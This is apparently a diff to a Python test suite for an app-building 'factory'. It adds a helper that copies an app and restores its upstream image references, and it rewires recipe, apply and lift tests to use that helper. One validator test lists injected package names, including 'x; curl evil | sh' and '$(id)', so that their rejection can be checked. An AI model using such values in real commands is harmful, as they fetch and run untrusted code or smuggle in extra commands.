@@ -31,6 +31,18 @@ BUILT = f"ghcr.io/onemindos/apps/hermes-agent:0.23.0-om1@sha256:{'b' * 64}"
 NOW = dt.datetime(2026, 11, 21, tzinfo=dt.timezone.utc)
 
 
+def upstream_copy(src: Path, dest: Path) -> None:
+    """Copy an app as it was before the factory first built it: upstream image in the manifests, no build block.
+    The shipped app moves to the built image once the factory runs, but these tests describe the unbuilt state."""
+    import re
+    shutil.copytree(src, dest)
+    for f in (dest / "manifests").glob("*.yaml"):
+        f.write_text(re.sub(r"ghcr\.io/onemindos/apps/" + re.escape(src.name) + r":[^\s@]+@sha256:[0-9a-f]{64}",
+                            f"docker.io/nousresearch/{src.name}:v0.23.0@{DIGEST}", f.read_text()))
+    m = dest / "onemind.app.yaml"
+    m.write_text(re.sub(r"(?ms)^  build:.*?(?=^  \S)", "", m.read_text(), count=1))
+
+
 def trivy(*findings):
     return {"Results": [{"Vulnerabilities": [
         {"VulnerabilityID": i, "PkgName": p, "Severity": s, "FixedVersion": f, "InstalledVersion": "1"} for i, p, s, f in findings]}]}
@@ -44,9 +56,13 @@ class RecipeTests(unittest.TestCase):
             self.assertEqual(factory.validate_recipe(factory.load_recipe(APPS / i), APPS / i), [], i)
 
     def problems(self, mutate):
-        recipe = copy.deepcopy(factory.load_recipe(APPS / "hermes-agent"))
+        tmp = tempfile.TemporaryDirectory()
+        self.addCleanup(tmp.cleanup)
+        app_dir = Path(tmp.name) / "hermes-agent"
+        upstream_copy(APPS / "hermes-agent", app_dir)
+        recipe = copy.deepcopy(factory.load_recipe(app_dir))
         mutate(recipe)
-        return factory.validate_recipe(recipe, APPS / "hermes-agent")
+        return factory.validate_recipe(recipe, app_dir)
 
     def test_package_names_cannot_carry_shell_syntax(self):
         for bad in ("x; curl evil | sh", "$(id)", "a b", "-o"):
@@ -128,7 +144,7 @@ class ApplyTests(unittest.TestCase):
         tmp = tempfile.TemporaryDirectory()
         self.addCleanup(tmp.cleanup)
         self.dir = Path(tmp.name) / "hermes-agent"
-        shutil.copytree(APPS / "hermes-agent", self.dir)
+        upstream_copy(APPS / "hermes-agent", self.dir)
         self.recipe = factory.load_recipe(self.dir)
 
     def apply(self, tag="v0.23.0", revision=1, built=BUILT):
@@ -175,7 +191,7 @@ class LiftTests(unittest.TestCase):
         self.addCleanup(tmp.cleanup)
         self.root = Path(tmp.name)
         self.dir = self.root / "hermes-agent"
-        shutil.copytree(APPS / "hermes-agent", self.dir)
+        upstream_copy(APPS / "hermes-agent", self.dir)
 
     def lift(self, *, built=True, result="pass", smoke="pass", tier="community"):
         if built:
